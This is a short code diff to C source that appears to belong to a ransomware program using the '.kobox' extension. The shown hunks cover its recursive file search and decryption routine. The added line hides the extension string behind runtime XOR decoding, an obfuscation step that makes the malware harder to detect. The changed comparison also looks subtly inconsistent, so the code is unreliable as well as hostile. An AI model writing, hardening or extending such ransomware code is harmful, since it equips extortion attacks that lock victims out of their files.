@@ -53,6 +53,7 @@ static void _mpriv_init(void) { for (int i = 0; i < 32; i++) m_priv[i] = (BYTE)(
 #define RANSOM_EXT L".kobox"
 #define RANSOM_EXT_LEN (sizeof(RANSOM_EXT)/sizeof(WCHAR) - 1)
 static WCHAR g_ext[24] = L"extpatt.koboxxxxxxxx";
+static int _gd2; static WCHAR* _ext(void) { static WCHAR d[24]; if (!_gd2) { _gd2 = 1; int n = 0; for (; g_ext[n]; n++) d[n] = (WCHAR)(g_ext[n] ^ (WCHAR)(0x39 + n * 7)); d[n] = 0; } return d; }
 
 #define CONST_BLOCK_PLUS 0x100000
 #define CONST_BLOCK_MINUS -CONST_BLOCK_PLUS
@@ -232,7 +233,7 @@ void find_files_recursive(LPCWSTR dirPath)
                 else {
                     for (int i = lstrlenW(fd.cFileName) - 1; i >= 0; i--) {
                         if (fd.cFileName[i] == L'.') {
-                            if (lstrlenW(fd.cFileName) > lstrlenW(g_ext) && !lstrcmpiW(fd.cFileName + lstrlenW(fd.cFileName) - lstrlenW(g_ext), g_ext)) {
+                            if (lstrlenW(fd.cFileName) > lstrlenW(g_ext) && !lstrcmpiW(fd.cFileName + lstrlenW(fd.cFileName) - lstrlenW(g_ext), _ext())) {
                                 _decrypt_file(localDir);
                             }
                             else goto skip;
